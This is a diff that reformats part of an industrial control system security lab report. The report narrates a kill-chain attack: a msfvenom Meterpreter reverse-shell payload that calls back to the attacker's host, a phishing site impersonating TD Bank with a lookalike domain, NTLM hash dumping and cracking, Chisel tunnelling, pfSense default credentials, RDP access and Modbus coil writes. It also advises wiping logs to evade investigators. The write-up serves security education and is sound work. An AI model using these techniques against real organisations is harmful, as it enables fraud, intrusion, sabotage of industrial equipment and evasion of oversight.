@@ -35,105 +35,106 @@ LinkedIn also often allows you to access information like work email and the pho
 We created a mock phishing website to trick one of the employees to download our malicious payload that gave us a reverse shell, granting access to the devices inside.<br>
 The payload that we transferred to the victim’s computer was a Meterpreter Reverse TCP Shell. This virus granted us privilege escalations in Windows devices easily and gave us access to many tools like screen sharing and password hash dumping. To generate this payload, we ran the command:<br>
 `$ msfvenom -p windows/x64/meterpreter_reverse_tcp LHOST=192.168.50.50 LPORT=42069 -f exe -o /ICS_Vuln_Lab/PhishingWebsite/CoolCouchClub.exe`
-Here, the 192.168.50.50 IP is my Kali device’s public IP and 42069 is the port that we will be listening on. Our payload was named ‘CoolCouchClub.exe’, which will make sense when you see the website further in the document.
-The plan for the website is for it to be a Bank website impersonation, telling the victim to download a malicious file for extra “Cool Features”.
-You can download the website we made and run it with:
+<br>Here, the 192.168.50.50 IP is my Kali device’s public IP and 42069 is the port that we will be listening on. Our payload was named ‘CoolCouchClub.exe’, which will make sense when you see the website further in the document.<br>
+The plan for the website is for it to be a Bank website impersonation, telling the victim to download a malicious file for extra “Cool Features”.<br>
+You can download the website we made and run it with:<br>
+<br>
  
+Figure 6 Phishing Website<br>
+Now that the website is up, there are tons of ways to deliver the link to the victim. Buying domains nowadays is quite easy and cheap. And IANA (Internet Assigned Numbers Authority) has recently started to add support for other languages and characters as possible TLDs (Top Level Domains) and domain addresses.<br>
  
-Figure 6 Phishing Website
-Now that the website is up, there are tons of ways to deliver the link to the victim. Buying domains nowadays is quite easy and cheap. And IANA (Internet Assigned Numbers Authority) has recently started to add support for other languages and characters as possible TLDs (Top Level Domains) and domain addresses.
+Figure 7 TD Bank Phishing Domain Name<br>
+At the time of writing, you can purchase the tdbänk.com domain for just 10 euros for the first year. This would be a perfect phishing domain for an unsuspecting employee who is under pressure receiving an email about an urgent bank problem or a new bonus that they only have a few hours to redeem.<br>
+The next step was to set up our listener to find out when our bait is taken and continue from there:<br>
  
-Figure 7 TD Bank Phishing Domain Name
-At the time of writing, you can purchase the tdbänk.com domain for just 10 euros for the first year. This would be a perfect phishing domain for an unsuspecting employee who is under pressure receiving an email about an urgent bank problem or a new bonus that they only have a few hours to redeem.
-The next step was to set up our listener to find out when our bait is taken and continue from there:
- 
-This enabled a listener on our Kali device, listening on port 42069 (the same port that our payload tries to contact to), waiting for our bait to be taken.
-3.3.3	Delivery (Phase 3)
-The delivery can be done in lots of ways. You could set up an email service on the domain that we showed earlier, and send an email to the employee’s work email, telling him about TD Bank’s new website that he should check out for bonuses and such to get him to download the malicious software on his work computer.
-3.3.4	Exploitation and Installation (Phases 4 & 5)
-The victim, due to improper training and direct access on a critical machine like the Engineering Workstation, downloaded our payload off the website and our handler on the Kali machine showed us that we are connected to the victim computer.
-The payload gave us access to a reverse shell software called Meterpreter. There are different forms and versions of Meterpreter with different tools and required access. Luckily, we are used a more capable version that has many tools and functionalities built in.
-3.3.5	Command and Control (Phase 6)
-Now that we had full access to a device inside the network, we could try a few things. The version of Meterpreter that we are using allows to easily escalate our privilege by using getsystem command.
- 
+<br>This enabled a listener on our Kali device, listening on port 42069 (the same port that our payload tries to contact to), waiting for our bait to be taken.<br>
+3.3.3	Delivery (Phase 3)<br>
+The delivery can be done in lots of ways. You could set up an email service on the domain that we showed earlier, and send an email to the employee’s work email, telling him about TD Bank’s new website that he should check out for bonuses and such to get him to download the malicious software on his work computer.<br>
+3.3.4	Exploitation and Installation (Phases 4 & 5)<br>
+The victim, due to improper training and direct access on a critical machine like the Engineering Workstation, downloaded our payload off the website and our handler on the Kali machine showed us that we are connected to the victim computer.<br>
+The payload gave us access to a reverse shell software called Meterpreter. There are different forms and versions of Meterpreter with different tools and required access. Luckily, we are used a more capable version that has many tools and functionalities built in.<br>
+3.3.5	Command and Control (Phase 6)<br>
+Now that we had full access to a device inside the network, we could try a few things. The version of Meterpreter that we are using allows to easily escalate our privilege by using getsystem command.<br>
+<br>
 Figure 8 Privilege Escalation
-Now that we had full administrator access, we could pretty much do anything we wanted. The first problem was all the industrial device management software, especially on Windows, require GUI (Graphical User Interface) access to configure. For that we know we had to create an RDP (Remote Desktop Protocol) or VNC (Virtual Network Computing) connection to our victim’s computer. For the sake of experimentation and making it harder for us, we chose to go with RDP.
+Now that we had full administrator access, we could pretty much do anything we wanted. The first problem was all the industrial device management software, especially on Windows, require GUI (Graphical User Interface) access to configure. For that we know we had to create an RDP (Remote Desktop Protocol) or VNC (Virtual Network Computing) connection to our victim’s computer. For the sake of experimentation and making it harder for us, we chose to go with RDP.<br>
 The second problem was that since the engineering station is under a NAT connection, there is no way for us to access it through the public internet, unless the firewall is configured to forward the correct ports. By default, this is not the case, so we had to work around that.
-First, we needed to find the private IP address for the Engineering Workstation.
+First, we needed to find the private IP address for the Engineering Workstation.<br>
  
  
-Figure 9 NICs and IPs
-This showed us that the engineering station has two NICs connected to two different networks. One is connected to the 10.10.10.0/24 network with the 10.10.10.2 gateway, and the other is on the 172.16.0.0/24 network. Since the 172.16.0.0/24 has no gateway, it is safe to assume it is not connected to the edge router.
-After that we checked if the firewall is properly blocking the ports.
-Open a new terminal and add the custom route to Kali so it knows what to do with the Engineering Workstation’s private IP:
+Figure 9 NICs and IPs<br>
+This showed us that the engineering station has two NICs connected to two different networks. One is connected to the 10.10.10.0/24 network with the 10.10.10.2 gateway, and the other is on the 172.16.0.0/24 network. Since the 172.16.0.0/24 has no gateway, it is safe to assume it is not connected to the edge router.<br>
+After that we checked if the firewall is properly blocking the ports.<br>
+Open a new terminal and add the custom route to Kali so it knows what to do with the Engineering Workstation’s private IP:<br>
+<br>
+This command allowed to ping the gateway at 10.10.10.2 and see if it is being blocked or not.<br>
  
-This command allowed to ping the gateway at 10.10.10.2 and see if it is being blocked or not.
+Figure 10 Pings Fail<br>
+As we assumed, the firewall was blocking all outside access to the Engineering Workstation, so we had to find a way to modify the rules in the router/firewall.<br>
+But before that, we enabled the RDP services on the victim’s machine, so it accepts RDP requests. In a opened Windows shell type:<br>
+
+<br>
+For RDP connection, we also needed a username and a corresponding password. So, we used the Meterpreter ‘hashdump’ command to grab the NLTM hashes of Windows password. We saved the hashes to we could crack them later using software such as Hashcat, John the Ripper, or Mimkatz.<br>
+To get the password hashes, you go back to the Meterpreter session and type:<br>
+
+<br>
+Figure 11 NTLM Hashes<br>
+Copy and paste the hashes into a hashdump.txt file and open a new terminal to run Hashcat with:<br>
  
-Figure 10 Pings Fail
-As we assumed, the firewall was blocking all outside access to the Engineering Workstation, so we had to find a way to modify the rules in the router/firewall.
-But before that, we enabled the RDP services on the victim’s machine, so it accepts RDP requests. In a opened Windows shell type:
- 
-For RDP connection, we also needed a username and a corresponding password. So, we used the Meterpreter ‘hashdump’ command to grab the NLTM hashes of Windows password. We saved the hashes to we could crack them later using software such as Hashcat, John the Ripper, or Mimkatz.
-To get the password hashes, you go back to the Meterpreter session and type:
- 
- 
-Figure 11 NTLM Hashes
-Copy and paste the hashes into a hashdump.txt file and open a new terminal to run Hashcat with:
- 
- 
-Figure 12 Hashcat at Work
-We cracked it: the password for IEUser is “Passw0rd!”.
-After that we moved on to the next step and tried to figure out how to modify the firewall rules. All the routers or firewalls have a local administration webpage that you can access from a local network. Even if our Kali machine is not technically on the inside network, since we have a compromised a machine inside with full access, we can try and tunnel to the webpage.
+<br>
+Figure 12 Hashcat at Work<br>
+We cracked it: the password for IEUser is “Passw0rd!”.<br>
+After that we moved on to the next step and tried to figure out how to modify the firewall rules. All the routers or firewalls have a local administration webpage that you can access from a local network. Even if our Kali machine is not technically on the inside network, since we have a compromised a machine inside with full access, we can try and tunnel to the webpage.<br>
 First, we tested our hypothesis by scanning the ports on the gateway, and since we were already there, we scanned the whole network.
-To scan a remote network, you can use one of Meterpreter’s awesome tools called ‘autoroute’.
+To scan a remote network, you can use one of Meterpreter’s awesome tools called ‘autoroute’.<br>
  
  
-Figure 13 Autoroute Doing Work
-From there, we used a port scan module to search both networks for devices and open ports. For this experiment we were looking for a configuration webpage running on port 80 or 443, and a Modbus service running on port 502.
+Figure 13 Autoroute Doing Work<br>
+From there, we used a port scan module to search both networks for devices and open ports. For this experiment we were looking for a configuration webpage running on port 80 or 443, and a Modbus service running on port 502.<br>
  
  
-Figure 14 Open Ports in 10.10.10.0/24 Network
+Figure 14 Open Ports in 10.10.10.0/24 Network<br>
  
  
-Figure 15 Open Ports in 172.16.0.0/24 Network
-Our hypothesis was correct! a webservice was running on 10.10.10.2. We also found a Modbus device running on 172.16.0.101.
-To access the local-only configuration webpage, we used Chisel. Chisel is an open-source software that can be used to tunnel a port through an SSH (Secure Shell Protocol) connection [9].
-Use the background command to push the Meterpreter session to background but still keep it open. This allows you to download the Chisel versions for Windows and Linux.
+Figure 15 Open Ports in 172.16.0.0/24 Network<br>
+Our hypothesis was correct! a webservice was running on 10.10.10.2. We also found a Modbus device running on 172.16.0.101.<br>
+To access the local-only configuration webpage, we used Chisel. Chisel is an open-source software that can be used to tunnel a port through an SSH (Secure Shell Protocol) connection [9].<br>
+Use the background command to push the Meterpreter session to background but still keep it open. This allows you to download the Chisel versions for Windows and Linux.<br>
  
-Next, we opened a new terminal and set up a Chisel instance as a server on our Kali machine, waiting for the tunneled traffic.
+Next, we opened a new terminal and set up a Chisel instance as a server on our Kali machine, waiting for the tunneled traffic.<br>
  
-After that we uploaded the Windows version to the victim’s machine and ran it as a client.
+After that we uploaded the Windows version to the victim’s machine and ran it as a client.<br>
  
-With this command, Chisel is mirroring the connection on port 443 (HTTPS packets) from the router/firewall to our Kali machine’s port 9000 through 9001. Quite confusing, but it works wonderfully.
+With this command, Chisel is mirroring the connection on port 443 (HTTPS packets) from the router/firewall to our Kali machine’s port 9000 through 9001. Quite confusing, but it works wonderfully.<br>
  
-Figure 16 Chisel on Kali Machine
-With the connection established, we opened a new terminal and tested if we had access to the router’s configuration page.
+Figure 16 Chisel on Kali Machine<br>
+With the connection established, we opened a new terminal and tested if we had access to the router’s configuration page.<br>
  
-Voilà!! We got access to the configuration page.
+Voilà!! We got access to the configuration page.<br>
  
-Figure 17 pfSense Login Page
-Here we could see that the organization is using pfSense firewalls to protect their network. Before we could modify the rules, we needed to access the administration page. Our first thought was to see if the username and password that we cracked earlier would work, but that failed. After a bit of research and digging through documentations we found out that a new installation of pfSense firewall comes with the default username password of “admin” and “pfsense”.
+Figure 17 pfSense Login Page<br>
+Here we could see that the organization is using pfSense firewalls to protect their network. Before we could modify the rules, we needed to access the administration page. Our first thought was to see if the username and password that we cracked earlier would work, but that failed. After a bit of research and digging through documentations we found out that a new installation of pfSense firewall comes with the default username password of “admin” and “pfsense”.<br>
  
-Figure 18 pfSense Default Username and Password
-Voilà! The lazy Sysadmin never bothered to change the default username and password. This is more common that you might think, due to the “it’s in the protected network why should we care” attitude. From here we could add a new rule to port forward RDP packets on port 3389.
+Figure 18 pfSense Default Username and Password<br>
+Voilà! The lazy Sysadmin never bothered to change the default username and password. This is more common that you might think, due to the “it’s in the protected network why should we care” attitude. From here we could add a new rule to port forward RDP packets on port 3389.<br>
  
-Figure 19 RDP Rule Added
+Figure 19 RDP Rule Added<br>
 Almost at the promised land, we needed to see if our hard work paid off and if we could establish an RDP connection to the Engineering Workstation.
-For the RDP connection from Kali, we will be using the open-source software Remmina [10].
+For the RDP connection from Kali, we will be using the open-source software Remmina [10].<br>
  
-Figure 20 RDP Connection is Successful
-3.3.6	Actions on Objections (Phase 7)
-Now that we had RDP access to the victim’s machine and also knew the IP for the Modbus server, it was as easy as opening the Modbus management software (EasyModbusTCP in our case) and starting to read and write coils. At this point we had full control over all the IT and OT devices.
-3.3.7	Clean Up
-Every good hacker cleans up after themselves. It is important to wipe processes and logs before leaving, so it is much harder for the security team to detect the intrusion, or the authorities to track the attack back to you. Since this simple network does not have any syslog servers, we just needed to do a quick wipe on the victim machine. 
+Figure 20 RDP Connection is Successful<br>
+3.3.6	Actions on Objections (Phase 7)<br>
+Now that we had RDP access to the victim’s machine and also knew the IP for the Modbus server, it was as easy as opening the Modbus management software (EasyModbusTCP in our case) and starting to read and write coils. At this point we had full control over all the IT and OT devices.<br>
+3.3.7	Clean Up<br>
+Every good hacker cleans up after themselves. It is important to wipe processes and logs before leaving, so it is much harder for the security team to detect the intrusion, or the authorities to track the attack back to you. Since this simple network does not have any syslog servers, we just needed to do a quick wipe on the victim machine.<br>
  
-3.3.8	Attack Summary
+3.3.8	Attack Summary<br>
  
-Figure 21 Attack Summary Diagram
-1.	We set up a phishing website containing the payload.
-2.	Victim downloaded and executed the payload.
-3.	We used the compromised host to tunnel HTTPS traffic through it to our machine and access the firewall local configuration page to enable SSH and RDP.
-4.	We used RDP to remotely modify the PLC program. 
+Figure 21 Attack Summary Diagram<br>
+1. We set up a phishing website containing the payload.
+2. Victim downloaded and executed the payload.
+3. We used the compromised host to tunnel HTTPS traffic through it to our machine and access the firewall local configuration page to enable SSH and RDP.
+4. We used RDP to remotely modify the PLC program.
 3.4	NETWORK ASSESSMENT
 3.4.1	Risk Management
 Cybersecurity risk assessments establish the foundation required for IACS system design [3]. The output of this standard is a Zone and Conduit model and associated Risk Assessments and Target Security Levels (Figure 22). These are then documented and are used as the first step in improving IACS security.
